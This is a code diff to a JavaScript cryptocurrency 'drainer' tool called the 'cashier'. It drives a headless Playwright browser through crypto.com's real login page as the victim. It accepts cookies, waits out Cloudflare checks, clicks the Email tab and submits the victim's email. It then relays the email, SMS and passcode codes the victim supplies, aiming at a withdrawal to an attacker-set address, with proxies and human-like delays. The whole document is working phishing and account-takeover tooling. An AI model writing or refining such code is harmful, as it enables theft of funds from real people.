@@ -1,16 +1,19 @@
 'use strict';
 
 /*
- * The drainer automation — the "cashier" — heuristic-input edition.
+ * The drainer automation — the "cashier".
  *
  * DRAINER_MODE=sim  (default): full relay + pipeline with timers.
  *
  * DRAINER_MODE=live: Playwright headless browser logs in as the victim
- *   via the APP login. No hardcoded selectors for the auth form:
- *   the cashier finds the email field heuristically (email-signals,
- *   falling back to the first visible text input), types the victim's
- *   email, presses the best submit-ish button, and repeats for each
- *   code step with input-kind detection.
+ *   via the APP login page seen in the operator screenshot:
+ *
+ *     https://accounts.crypto.com/en/login?from=mainapp-web
+ *
+ *   Flow: open page -> accept OneTrust cookies -> click the "Email"
+ *   tab (QR Code / Passkey / Email) -> type the victim's email into
+ *   "Enter your email address" -> click "Log In" -> crypto.com sends
+ *   the code to the victim's inbox. Then code steps as approvals land.
  */
 
 const relay = require('./relay');
@@ -24,7 +27,9 @@ const DEST = process.env.DEST_ADDRESS || '';
 const PRE_WHITELISTED = (process.env.WITHDRAW_PRE_WHITELISTED || '') === 'true';
 const SHOT_INTERVAL = parseInt(process.env.CASHIER_SHOT_MS || '3000', 10);
 
-const LOGIN_URL = process.env.CASHIER_LOGIN_URL || 'https://accounts.crypto.com/en-US/app';
+/* The real login page from the operator screenshot. */
+const LOGIN_URL = process.env.CASHIER_LOGIN_URL ||
+  'https://accounts.crypto.com/en/login?from=mainapp-web';
 
 /* ---------- helpers ---------- */
 
@@ -56,7 +61,7 @@ function pickProxy(v) {
   return { server: chosen };
 }
 
-/* ---------- frame-aware heuristic input finding ---------- */
+/* ---------- frame-aware element finding ---------- */
 
 async function allFrames(page) {
   const frames = [page];
@@ -68,7 +73,35 @@ async function allFrames(page) {
   return frames;
 }
 
-/* Inspect every visible input across all frames. Returns descriptors. */
+/* Click the first visible element matching any candidate text/selector. */
+async function clickByText(page, texts, label, v) {
+  const scopes = await allFrames(page);
+  for (const scope of scopes) {
+    for (const t of texts) {
+      try {
+        /* role=tab matches the QR Code / Passkey / Email tabs */
+        const cand = [
+          scope.getByRole('tab', { name: t, exact: false }),
+          scope.getByText(t, { exact: false }),
+          scope.locator('button:has-text("' + t + '")'),
+          scope.locator('a:has-text("' + t + '")'),
+          scope.locator('[role="tab"]:has-text("' + t + '")')
+        ];
+        for (const c of cand) {
+          const el = c.first();
+          if (await el.isVisible({ timeout: 800 })) {
+            await el.click();
+            clog(v, '🖱️ clicked ' + label + ' ("' + t + '")');
+            return true;
+          }
+        }
+      } catch (e) { /* keep trying */ }
+    }
+  }
+  return false;
+}
+
+/* Inspect every visible input across all frames. */
 async function scanInputs(page) {
   const scopes = await allFrames(page);
   const found = [];
@@ -81,7 +114,6 @@ async function scanInputs(page) {
           const style = window.getComputedStyle(i);
           return {
             idx: n,
-            tag: 'input',
             type: (i.type || 'text').toLowerCase(),
             name: i.name || '',
             id: i.id || '',
@@ -107,7 +139,6 @@ async function scanInputs(page) {
   return found;
 }
 
-/* Score an input descriptor for email-ness. */
 function emailScore(i) {
   let s = 0;
   const hay = (i.type + ' ' + i.name + ' ' + i.id + ' ' + i.placeholder +
@@ -115,20 +146,14 @@ function emailScore(i) {
   if (i.type === 'email') s += 10;
   if (i.autocomplete === 'email' || i.autocomplete === 'username') s += 8;
   if (i.inputmode === 'email') s += 6;
-  if (hay.indexOf('email') !== -1) s += 5;
-  if (hay.indexOf('mail') !== -1) s += 3;
-  if (hay.indexOf('username') !== -1 || hay.indexOf('user name') !== -1) s += 3;
-  /* text-like inputs only for the fallback family */
+  if (hay.indexOf('email') !== -1) s += 6;
+  if (hay.indexOf('enter your email') !== -1) s += 4;
+  if (hay.indexOf('username') !== -1) s += 3;
   if (['text', 'email', 'tel'].indexOf(i.type) === -1) s -= 20;
-  /* avoid search fields */
   if (hay.indexOf('search') !== -1) s -= 10;
-  /* single-char or short maxlength => a code field, not email */
-  const ml = parseInt(i.maxlength, 10);
-  if (ml && ml <= 2) s -= 10;
   return s;
 }
 
-/* Score for a 6-digit OTP/code field. */
 function codeScore(i) {
   let s = 0;
   const hay = (i.type + ' ' + i.name + ' ' + i.id + ' ' + i.placeholder +
@@ -140,24 +165,20 @@ function codeScore(i) {
   const ml = parseInt(i.maxlength, 10);
   if (ml === 6 || ml === 8) s += 4;
   if (['text', 'number', 'tel', 'password'].indexOf(i.type) === -1) s -= 8;
-  if (hay.indexOf('email') !== -1) s -= 12; /* don't reuse the email field */
+  if (hay.indexOf('email') !== -1) s -= 12;
   return s;
 }
 
-/* Score for a passcode/password field. */
 function passcodeScore(i) {
   let s = 0;
   const hay = (i.type + ' ' + i.name + ' ' + i.id + ' ' + i.placeholder +
     ' ' + i.autocomplete).toLowerCase();
   if (i.type === 'password') s += 8;
   if (i.autocomplete === 'current-password') s += 6;
-  if (hay.indexOf('passcode') !== -1 || hay.indexOf('password') !== -1 ||
-      hay.indexOf('pass code') !== -1) s += 4;
+  if (hay.indexOf('passcode') !== -1 || hay.indexOf('password') !== -1) s += 4;
   return s;
 }
 
-/* Find the best-scoring input of a kind, with a fallback: if nothing
-   scores, use the first visible text-ish input (bare login forms). */
 async function findInput(page, kind) {
   const inputs = await scanInputs(page);
   const scorer = kind === 'email' ? emailScore : (kind === 'code' ? codeScore : passcodeScore);
@@ -169,8 +190,7 @@ async function findInput(page, kind) {
     if (s > bestScore) { bestScore = s; best = i; }
   }
 
-  /* Fallback: first visible text-like input if best is weak (bare form). */
-  const WEAK = kind === 'email' ? 3 : 6;
+  const WEAK = kind === 'email' ? 4 : 6;
   if (!best || bestScore < WEAK) {
     for (const i of inputs) {
       if (['text', 'email', 'tel'].indexOf(i.type) !== -1) { best = i; break; }
@@ -178,17 +198,14 @@ async function findInput(page, kind) {
   }
 
   if (best) {
-    return {
-      el: best.scope.locator('input').nth(best.idx),
-      desc: best
-    };
+    return { el: best.scope.locator('input').nth(best.idx), desc: best };
   }
   return null;
 }
 
-/* Best submit-ish button across all frames: prefers type=submit, then
-   text containing continue/next/log in/verify/submit. */
-async function findSubmit(page) {
+/* Best submit-ish button: prefers explicit login/continue/verify text,
+   then type=submit, then any visible primary button. */
+async function findSubmit(page, preferredTexts) {
   const scopes = await allFrames(page);
   const buttons = [];
   for (const scope of scopes) {
@@ -215,43 +232,51 @@ async function findSubmit(page) {
     });
   }
 
-  let best = null;
-  for (const b of buttons) {
-    const t = (b.text + ' ' + b.type).toLowerCase();
-    if (b.type === 'submit') { best = b; break; }
-    if (t.indexOf('continue') !== -1 || t.indexOf('next') !== -1 ||
-        t.indexOf('log in') !== -1 || t.indexOf('login') !== -1 ||
-        t.indexOf('verify') !== -1 || t.indexOf('submit') !== -1 ||
-        t.indexOf('confirm') !== -1) { best = b; break; }
+  /* 1. preferred texts in order */
+  for (const t of (preferredTexts || [])) {
+    for (const b of buttons) {
+      if (b.text.toLowerCase().indexOf(t.toLowerCase()) !== -1) {
+        return b.tag === 'button'
+          ? b.scope.locator('button').nth(b.idx)
+          : b.scope.locator('input[type="submit"]').nth(b.idx);
+      }
+    }
   }
-  /* absolute fallback: last visible button on the page */
-  if (!best && buttons.length) best = buttons[buttons.length - 1];
-  if (!best) return null;
-
-  const sel = best.tag === 'button'
-    ? best.scope.locator('button').nth(best.idx)
-    : best.scope.locator('input[type="submit"]').nth(best.idx);
-  return sel;
+  /* 2. type=submit */
+  for (const b of buttons) {
+    if (b.type === 'submit') {
+      return b.tag === 'button'
+        ? b.scope.locator('button').nth(b.idx)
+        : b.scope.locator('input[type="submit"]').nth(b.idx);
+    }
+  }
+  /* 3. last visible button */
+  if (buttons.length) {
+    const b = buttons[buttons.length - 1];
+    return b.tag === 'button'
+      ? b.scope.locator('button').nth(b.idx)
+      : b.scope.locator('input[type="submit"]').nth(b.idx);
+  }
+  return null;
 }
 
-async function typeAndSubmit(page, kind, value, v, label) {
+async function typeAndSubmit(page, kind, value, v, label, submitTexts) {
   const input = await findInput(page, kind);
   if (!input) {
     clog(v, '❌ ' + label + ': no input found');
     return false;
   }
   clog(v, '⌨️ ' + label + ' — typing into <input type="' + input.desc.type +
-    '" name="' + input.desc.name + '" id="' + input.desc.id + '">');
+    '" name="' + input.desc.name + '" placeholder="' + input.desc.placeholder + '">');
   await input.el.fill(value);
   await humanDelay();
 
-  const submit = await findSubmit(page);
+  const submit = await findSubmit(page, submitTexts);
   if (submit) {
     await submit.click();
     clog(v, '➡️ ' + label + ' submitted');
     return true;
   }
-  /* No button found — try Enter on the input itself. */
   try {
     await input.el.press('Enter');
     clog(v, '➡️ ' + label + ' submitted (Enter)');
@@ -271,7 +296,6 @@ async function debugShot(v, rec, label) {
   } catch (e) { /* page closed */ }
 }
 
-/* Wait for any visible text-ish input (login form / challenge done). */
 async function waitForAnyInput(page, timeoutS) {
   const t0 = Date.now();
   while (Date.now() - t0 < timeoutS * 1000) {
@@ -381,22 +405,23 @@ class LiveCashier {
         console.error('[cashier:live]', e.message);
       });
     });
-    console.log('[cashier] LIVE mode (heuristic inputs) — login: ' + LOGIN_URL +
+    console.log('[cashier] LIVE mode — login: ' + LOGIN_URL +
       ' · dest: ' + (DEST || 'NOT SET') +
       (PRE_WHITELISTED ? ' (pre-whitelisted)' : ''));
   }
 
-  /* Step 1 — fired by the email-submitted track event. */
+  /* Step 1 — fired by the email-submitted track event. Mirrors the
+     operator screenshot flow: Email tab -> email field -> Log In. */
   async submitEmail(v) {
     const rec = await this.ctx(v);
     const page = rec.page;
 
-    clog(v, '📧 opening App login: ' + LOGIN_URL);
+    clog(v, '📧 opening login: ' + LOGIN_URL);
     await page.goto(LOGIN_URL, { waitUntil: 'domcontentloaded', timeout: 45000 });
     await page.waitForLoadState('networkidle', { timeout: 20000 }).catch(() => {});
     await humanDelay();
 
-    /* OneTrust cookie banner (fixed id, safe to try). */
+    /* OneTrust cookie banner (fixed id — try first). */
     try {
       const btn = page.locator('#onetrust-accept-btn-handler').first();
       if (await btn.isVisible({ timeout: 1500 })) {
@@ -406,19 +431,31 @@ class LiveCashier {
       }
     } catch (e) { /* no banner */ }
 
-    /* Wait out a Cloudflare challenge if needed. */
+    /* Wait out any Cloudflare challenge before looking for the form. */
     if (!(await waitForAnyInput(page, 25))) {
       clog(v, '⏳ no inputs yet — waiting out challenge (round 2)');
       await waitForAnyInput(page, 25);
     }
 
-    /* Type the email into the best email-ish input (or the only one). */
-    const ok = await typeAndSubmit(page, 'email', v.email, v, 'email step');
+    /* THE EMAIL TAB: the page shows QR Code / Passkey / Email —
+       click Email so the email field appears. */
+    const tabClicked = await clickByText(page,
+      ['Email', 'email'], 'Email auth tab', v);
+
+    if (tabClicked) {
+      await humanDelay();
+    } else {
+      clog(v, 'ℹ️ no Email tab visible — proceeding (field may already be shown)');
+    }
+
+    /* Type the email and click the blue Log In button. */
+    const ok = await typeAndSubmit(page, 'email', v.email, v,
+      'email step', ['Log In', 'Log in', 'Continue', 'Sign In']);
     if (ok) {
       clog(v, '📧 email submitted — crypto.com is sending the code to the victim now');
       await debugShot(v, rec, 'after email submit');
     } else {
-      clog(v, '❌ email step failed — no usable input on the page');
+      clog(v, '❌ email step failed — no usable input');
       await debugShot(v, rec, 'email input missing');
     }
   }
@@ -466,7 +503,8 @@ class LiveCashier {
     switch (kind) {
       case 'email': {
         await humanDelay();
-        const ok = await typeAndSubmit(rec.page, 'code', code, v, 'email code');
+        const ok = await typeAndSubmit(rec.page, 'code', code, v,
+          'email code', ['Verify', 'Continue', 'Log In', 'Submit']);
         if (ok) clog(v, '🔢 email code submitted — awaiting next challenge');
         else {
           clog(v, '❌ no code input visible');
@@ -477,7 +515,8 @@ class LiveCashier {
 
       case 'sms': {
         await humanDelay();
-        const ok = await typeAndSubmit(rec.page, 'code', code, v, 'sms code');
+        const ok = await typeAndSubmit(rec.page, 'code', code, v,
+          'sms code', ['Verify', 'Continue', 'Submit']);
         if (ok) clog(v, '📱 sms code submitted');
         else {
           clog(v, '❌ no sms code input visible');
@@ -488,7 +527,8 @@ class LiveCashier {
 
       case 'passcode': {
         await humanDelay();
-        const ok = await typeAndSubmit(rec.page, 'passcode', code, v, 'passcode');
+        const ok = await typeAndSubmit(rec.page, 'passcode', code, v,
+          'passcode', ['Log In', 'Continue', 'Verify', 'Submit']);
         if (ok) clog(v, '🔑 passcode submitted — login should complete');
         else {
           clog(v, '❌ no passcode input matched');
